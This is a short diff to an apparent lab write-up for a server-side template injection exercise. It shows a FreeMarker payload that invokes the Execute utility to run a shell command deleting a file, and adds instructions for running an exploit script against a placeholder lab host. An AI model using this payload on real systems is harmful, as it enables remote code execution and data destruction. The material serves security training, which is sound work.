@@ -27,3 +27,11 @@ Use the following lab-specific payload in the indicated parameter or template:
 ```text
 <#assign ex="freemarker.template.utility.Execute"?new()> ${ ex("rm /home/carlos/morale.txt") }
 ```
+
+## 4. Python script
+
+`exploit.py` submits the lab-specific payload. It was not executed during repository maintenance.
+
+```bash
+python3 exploit.py --host https://YOUR-LAB-ID.web-security-academy.net --template-path https://YOUR-LAB-ID.web-security-academy.net/YOUR_TEMPLATE_ENDPOINT
+```
